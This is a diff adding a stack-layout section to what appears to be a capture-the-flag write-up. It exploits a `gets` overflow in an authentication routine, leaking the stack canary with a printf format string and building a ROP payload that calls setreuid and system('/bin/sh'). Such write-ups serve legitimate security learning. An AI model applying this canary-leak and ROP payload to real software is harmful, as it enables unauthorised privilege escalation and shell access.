@@ -41,6 +41,24 @@ offset 88 : ROP chain (return address)
 
 Since `gets` overflows **at that moment**, the later `create_session`, password check, and vault-reveal logic are all moot → **the entire auth is bypassed**. Unbounded → **no pivot needed**.
 
+### Stack diagram — frame of `authenticate` at `gets()`
+
+```
+ high addr ┌────────────────────────┐
+  off 88   │ ROP chain               │ ◄── setreuid(1027,1027); system("/bin/sh")
+           ├────────────────────────┤ ◄── return address
+  off 80   │ saved RBP      (8)       │ ◄── b"B"*8
+  off 72   │ stack canary   (8)       │ ◄── p64(canary)   ← leaked via printf %11$p
+           ├────────────────────────┤        (leak must fit fgets(0x20)=31B → use %9$p..%13$p)
+  off 0    │ buf padding   (72)       │ ◄── b"A"*72    gets() ▲  (unbounded)
+ low addr  └────────────────────────┘
+
+payload = b"A"*72 + p64(canary) + b"B"*8 + rop
+```
+
+Same shape as level09, only smaller — the catch is that the **leak** format string
+must fit `fgets(0x20)` (31 bytes), or its leftover contaminates this `gets`.
+
 ---
 
 ## 3. ROP Chain — `setreuid` + `system`
